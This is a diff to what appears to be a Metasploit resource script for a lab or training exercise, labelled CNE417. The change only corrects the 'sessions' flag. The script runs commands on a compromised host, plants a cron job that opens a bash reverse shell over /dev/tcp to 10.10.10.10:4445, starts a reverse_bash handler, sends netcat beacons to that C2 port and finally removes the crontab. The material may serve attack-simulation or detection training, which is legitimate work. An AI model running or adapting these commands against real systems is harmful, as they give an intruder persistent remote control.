@@ -32,11 +32,11 @@ sleep 20
 sessions -l
 
 echo === stage 5a post exploitation over that session ===
-sessions -C "id; uname -a; hostname; ls /"
+sessions -c "id; uname -a; hostname; ls /"
 sleep 10
 
 echo === stage 5b persistence and the second channel ===
-sessions -C "crontab -l; (crontab -l 2>/dev/null; echo '* * * * * bash -i >& /dev/tcp/10.10.10.10/4445 0>&1') | crontab -; crontab -l"
+sessions -c "crontab -l; (crontab -l 2>/dev/null; echo '* * * * * bash -i >& /dev/tcp/10.10.10.10/4445 0>&1') | crontab -; crontab -l"
 use exploit/multi/handler
 set PAYLOAD cmd/unix/reverse_bash
 set LPORT 4445
@@ -44,14 +44,14 @@ set ExitOnSession false
 exploit -j
 sleep 15
 echo === stage 5b three beacons to the second channel on 4445 ===
-sessions -C "echo CNE417_C2_BEACON_1 | nc -w 3 10.10.10.10 4445"
+sessions -c "echo CNE417_C2_BEACON_1 | nc -w 3 10.10.10.10 4445"
 sleep 12
-sessions -C "echo CNE417_C2_BEACON_2 | nc -w 3 10.10.10.10 4445"
+sessions -c "echo CNE417_C2_BEACON_2 | nc -w 3 10.10.10.10 4445"
 sleep 12
-sessions -C "echo CNE417_C2_BEACON_3 | nc -w 3 10.10.10.10 4445"
+sessions -c "echo CNE417_C2_BEACON_3 | nc -w 3 10.10.10.10 4445"
 sleep 12
 echo === stage 5c the sessions after the beacons ===
 sessions -l
-sessions -C "crontab -r; crontab -l"
+sessions -c "crontab -r; crontab -l"
 spool off
 exit
